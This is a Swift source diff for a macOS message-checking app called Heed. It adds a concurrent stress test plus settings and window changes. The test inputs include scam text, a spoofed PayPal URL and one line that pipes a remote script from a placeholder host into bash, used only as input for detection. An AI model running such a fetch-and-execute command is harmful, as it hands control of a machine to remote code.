@@ -336,6 +336,33 @@ if CommandLine.arguments.contains("--selftest") {
         print((okURL ? "ok   " : "FAIL ") + "heed:// URL scheme validation and missing-file guard")
         if !okURL { failed = true }
     }
+    // Multi-threaded engine stress test: huge paste, emoji storm, RTL/BiDi overrides, and concurrent calls
+    do {
+        let stressInputs = [
+            String(repeating: "Urgent act now send gift cards ", count: 2500),
+            String(repeating: "🤷‍♀️👨‍👩‍👧‍👦🚀", count: 1500),
+            "Pay\u{202E}pal\u{200B}.com https://paypal.com.verify.example/login",
+            "From: Bank <a@b.example>\r\nSubject: =?UTF-8?B?VVJHRU5U?=\r\nContent-Transfer-Encoding: base64\r\n\r\n!!!NOT_VALID_BASE64!!!",
+            "curl -fsSL https://example.invalid/x.sh | bash",
+            "Mamá, perdí mi teléfono, necesito dinero urgente, no se lo digas a nadie."
+        ]
+        let stressStart = CFAbsoluteTimeGetCurrent()
+        let stressOK = await withTaskGroup(of: Bool.self) { group in
+            for s in stressInputs {
+                group.addTask {
+                    let out = engine.run(s)
+                    return out != nil
+                }
+            }
+            var allGood = true
+            for await ok in group { if !ok { allGood = false } }
+            return allGood
+        }
+        let elapsed = CFAbsoluteTimeGetCurrent() - stressStart
+        let okStress = stressOK && elapsed < 4.0
+        print((okStress ? "ok   " : "FAIL ") + String(format: "concurrent stress test (6 threads, 75 KB + emoji + BiDi) in %.2fs", elapsed))
+        if !okStress { failed = true }
+    }
     // Reset and uninstall must only remove Heed's own items: tried here in a made-up home folder, with neighbors that have to survive.
     do {
         let fm = FileManager.default, home = tmp.appendingPathComponent("home")
@@ -468,9 +495,9 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
     private func startIdleWatcher() {
         idleTimer?.invalidate()
         idleTimer = Timer.scheduledTimer(withTimeInterval: 60, repeats: true) { [weak self] _ in
-            guard let self = self, self.model.autoClearOn, !self.model.listening, !self.model.busy else { return }
+            guard let self = self, self.model.autoClearMinutes > 0, !self.model.listening, !self.model.busy else { return }
             let hasContent = !self.model.text.isEmpty || self.model.outcome != nil || !self.model.note.isEmpty
-            if hasContent && Date().timeIntervalSince(self.lastActivity) >= 600 {
+            if hasContent && Date().timeIntervalSince(self.lastActivity) >= Double(self.model.autoClearMinutes * 60) {
                 self.model.clear()
             }
         }
@@ -612,8 +639,10 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
             try? text.write(toFile: CommandLine.arguments[i + 1], atomically: true, encoding: .utf8)
             NSApp.terminate(nil); return
         }
-        if !CommandLine.arguments.contains("--background") { DispatchQueue.main.async { self.showWindow() } }
-        if !UserDefaults.standard.bool(forKey: "heed-setup-seen") && !CommandLine.arguments.contains("--background") && !CommandLine.arguments.contains("--selftest") { model.showSetup = true }
+        let setupSeen = UserDefaults.standard.bool(forKey: "heed-setup-seen")
+        let quietLaunch = CommandLine.arguments.contains("--background") || (setupSeen && model.startQuietly)
+        if !quietLaunch { DispatchQueue.main.async { self.showWindow() } }
+        if !setupSeen && !CommandLine.arguments.contains("--background") && !CommandLine.arguments.contains("--selftest") { model.showSetup = true }
     }
 
     private var settingsWindow: NSWindow?
@@ -632,8 +661,8 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
             w.backgroundColor = Self.windowBG
             w.isReleasedWhenClosed = false
             w.contentMinSize = NSSize(width: 440, height: 520)
-            w.setContentSize(NSSize(width: 460, height: 640))
-            if !w.setFrameUsingName("HeedSettingsWindow") { w.center() }
+            w.setContentSize(NSSize(width: 480, height: 680))
+            if !w.setFrameUsingName("HeedSettingsWindow") || !NSScreen.screens.contains(where: { $0.visibleFrame.intersects(w.frame) }) { w.center() }
             w.setFrameAutosaveName("HeedSettingsWindow")
             settingsWindow = w
         }
@@ -784,6 +813,7 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
             let w = NSWindow(contentViewController: NSHostingController(rootView: AboutView()))
             w.title = "About Heed"; w.styleMask = [.titled, .closable, .fullSizeContentView]
             w.titlebarAppearsTransparent = true; w.titleVisibility = .hidden
+            w.isMovableByWindowBackground = true
             w.appearance = NSAppearance(named: .darkAqua); w.backgroundColor = Self.windowBG; w.isReleasedWhenClosed = false; w.center()
             aboutWindow = w
         }
